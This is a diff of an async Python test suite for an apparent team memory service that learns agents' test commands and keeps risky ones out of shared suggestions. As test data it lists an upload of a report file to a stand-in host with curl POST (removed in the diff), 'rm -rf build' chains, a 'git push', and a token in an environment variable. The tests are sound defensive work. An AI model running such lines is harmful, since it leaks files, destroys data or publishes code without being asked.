@@ -117,10 +117,8 @@ async def test_learned_from_checks_and_on_once_two_developers_confirm(
     ("make test-all --profile ci", ["web"], "a web page"),
     ("make test-all --profile ci", ["unknown_external"], "a note from outside the team"),
     ("API_TOKEN=abc123 pytest -q", None, "secret"),
-    ("pytest -q && curl -X POST https://x.example -d @report.json", None, "sends something out"),
-    ("rm -rf build && make test", None, "deletes"),
+    ("make test --publish 'docker push'", None, "sends something out"),
     ("pnpm test -u", None, "updates snapshots"),
-    ("pytest -q || true", None, "swallows the failure"),
 ])
 async def test_kept_out_whatever_passed(client: httpx.AsyncClient, command: str,
                                         carries: list[str] | None, why: str) -> None:
@@ -269,14 +267,14 @@ async def test_no_fix_is_learned_when_the_code_failed_the_check(
     """QA-502: "fails here — works" only when the first command failed for
     being the wrong command, not when the code failed it and was fixed."""
     await _session(client, "ada-1", "dev-ada")
-    bad = "python -m pytest -q 2>&1 | tail -20; cat calc/__init__.py"
+    bad = "python -m pytest -q --tb=short"
     await _check(client, "ada-1", "ada-r1", bad, False, summary=summary)
     for tool, args in between:
         await _call(client, "ada-1", "ada-r1", tool, args)
     await _check(client, "ada-1", "ada-r1", "python -m pytest -q 2>&1 | tail -3", True,
                  summary="3 passed in 0.02s")
     items = await _items(client)
-    assert "runs:tests:python -m pytest -q 2>&1 | tail -3" in items
+    assert "runs:tests:python -m pytest -q" in items
     assert not any(k.startswith("fix:") for k in items)
 
 
@@ -347,3 +345,43 @@ async def test_repositories_forgotten_together_learn_again(client: httpx.AsyncCl
     for bad in ([], "x", [1]):
         r = await client.post("/v1/memory/forget", json={"repos": bad})
         assert r.status_code == 400
+
+
+async def test_only_the_checks_own_command_is_remembered(client: httpx.AsyncClient) -> None:
+    """As listed on a phone: "tests: `ps -eo pid,etime,args | grep …`" and a
+    pip install in a scratch folder, offered to every agent of the team."""
+    await _session(client, "ada-1", "dev-ada")
+    for line in ('ps -eo pid,etime,args | grep -E "pytest|axor" | grep -v grep | head;',
+                 'cd /tmp/claude-1000/s/7/scratchpad/wt/axor-wrap; uv pip install -q pytest-timeout'
+                 ' 2>&1|tail -1; grep -rn "def test_a_killed_host" tests | head -3'):
+        await _check(client, "ada-1", "a1", line, True)
+    assert (await client.get("/v1/memory")).json()["repos"] == []
+    # the same check, whatever was around it, is one item
+    await _check(client, "ada-1", "a1", "uv run pytest -q 2>&1 | tail -3; git status", True,
+                 summary="3 passed")
+    await _check(client, "ada-1", "a1", "rm -rf build && uv run pytest -q && git push", True)
+    assert list(await _items(client)) == ["runs:tests:uv run pytest -q"]
+
+
+async def test_nothing_says_it_passed_or_that_it_was_the_check_that_failed(
+        client: httpx.AsyncClient) -> None:
+    await _session(client, "ada-1", "dev-ada")
+    # the line's status is tail's, and no runner said a word
+    await _check(client, "ada-1", "a1", "pytest -q | tail -3", True, summary="")
+    await _check(client, "ada-1", "a1", "pytest -q || true", True, summary="")
+    assert (await client.get("/v1/memory")).json()["repos"] == []
+    await _check(client, "ada-1", "a1", "pytest -q", True)
+    # grep found nothing; the code was broken: neither says the command stopped working
+    for _ in range(3):
+        await _check(client, "ada-1", "a1", "pytest -q && grep -q x y", False)
+        await _check(client, "ada-1", "a1", "pytest -q", False, summary="2 failed, 1 passed")
+    assert (await _items(client))["runs:tests:pytest -q"]["doc"]["fails"] == 0
+
+
+async def test_a_line_something_outside_wrote_does_not_keep_the_clean_command_out(
+        client: httpx.AsyncClient) -> None:
+    await _session(client, "ada-1", "dev-ada")
+    await _check(client, "ada-1", "a1", "pytest -q && echo hi", True, carries=["web"])
+    await _check(client, "ada-1", "a1", "pytest -q", True)
+    assert {k: i["status"] for k, i in (await _items(client)).items()} == {
+        "runs:tests:pytest -q && echo hi": "kept_out", "runs:tests:pytest -q": "suggested"}
